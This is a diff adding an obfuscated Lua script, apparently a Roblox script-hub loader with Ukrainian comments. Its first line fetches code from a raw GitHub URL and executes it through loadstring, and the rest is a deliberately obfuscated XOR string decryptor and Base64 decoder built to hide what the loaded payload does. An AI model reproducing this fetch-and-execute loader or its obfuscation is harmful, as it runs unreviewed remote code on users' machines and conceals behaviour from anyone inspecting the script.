@@ -1,0 +1,90 @@
+-- Початкове завантаження зовнішнього скрипта
+loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/Zi.lua"))()
+
+-- Основні локальні змінні та посилання на бітові операції
+local gd, Cc, de, qd, Ge, Kf = bit32.bxor, pairs, getmetatable, type
+local je, Ra, Bd, Aa, J, ld, Q, I, pa, tb, Se, vb, ec, Kc, Sd, Be, tf, e_, ob, zd, kc, Vb, fd, Va, Ze, Mc, tc, Oe, lc, yd, Bf, Df, Je, Kd, ib, Zc, Od, ma, Ha, ge, y, Fa, za, Ke;
+
+zd = (getfenv());
+I, tc, ib = (string.char), (string.byte), (bit32.bxor);
+
+-- Функція розшифрування рядків (Od)
+Od = function(Qf, ub)
+    local yc, te, wa, qc, ue, uc, Tc, nd;
+    uc, te = function(Lc, Ka, le)
+        te[le] = gd(Ka, 52867) - gd(Lc, 61075)
+        return te[le]
+    end, {};
+    
+    ue = te[16490] or uc(51264, 63326, 16490)
+    
+    while ue ~= 62554 do
+        if ue < 24684 then
+            if ue >= 8096 then
+                if ue <= 8096 then
+                    nd = nd + qc;
+                    Tc = nd
+                    if nd ~= nd then
+                        ue = 10343
+                    else
+                        ue = te[-9045] or uc(7802, 106454, -9045)
+                    end
+                else
+                    return yc
+                end
+            else
+                yc = '';
+                qc, wa, ue, nd = 1, (#Qf - 1) + 227, 47848, 227
+            end
+        elseif ue > 47848 then
+            yc, ue = yc .. I(ib(tc(Qf, (Tc - 227) + 1), tc(ub, (Tc - 227) % #ub + 1))), te[20451] or uc(52953, 61801, 20451)
+        elseif ue > 24684 then
+            Tc = nd
+            if wa ~= wa then
+                ue = te[3795] or uc(60351, 58128, 3795)
+            else
+                ue = 24684
+            end
+        else
+            if (qc >= 0 and nd > wa) or ((qc < 0 or qc ~= qc) and nd < wa) then
+                ue = 10343
+            else
+                ue = 52124
+            end
+        end
+    end
+end;
+
+-- Решта допоміжних функцій
+Ha = (select);
+Vb = (function(...) return { [1] = { ... }, [2] = Ha('#', ...) } end);
+
+tf = ((function()
+    local function H(qa, ua, n_)
+        if ua > n_ then return end
+        return qa[ua], H(qa, ua + 1, n_)
+    end
+    return H
+end)());
+
+Df, ob = (string.gsub), (string.char);
+
+-- Декодер Base64
+ld = (function(k)
+    k = Df(k, '[^ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/=]', '')
+    return (k:gsub('.', function(hd)
+        if (hd == '=') then return '' end
+        local ff, Bb = '', (('ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'):find(hd) - 1)
+        for fe = 6, 1, -1 do
+            ff = ff .. (Bb % 2 ^ fe - Bb % 2 ^ (fe - 1) > 0 and '1' or '0')
+        end
+        return ff
+    end):gsub('%d%d%d?%d?%d?%d?%d?%d?', function(Hd)
+        if (#Hd ~= 8) then return '' end
+        local De = 0
+        for Mb = 1, 8 do
+            De = De + (Hd:sub(Mb, Mb) == '1' and 2 ^ (8 - Mb) or 0)
+        end
+        return ob(De)
+    end))
+end);
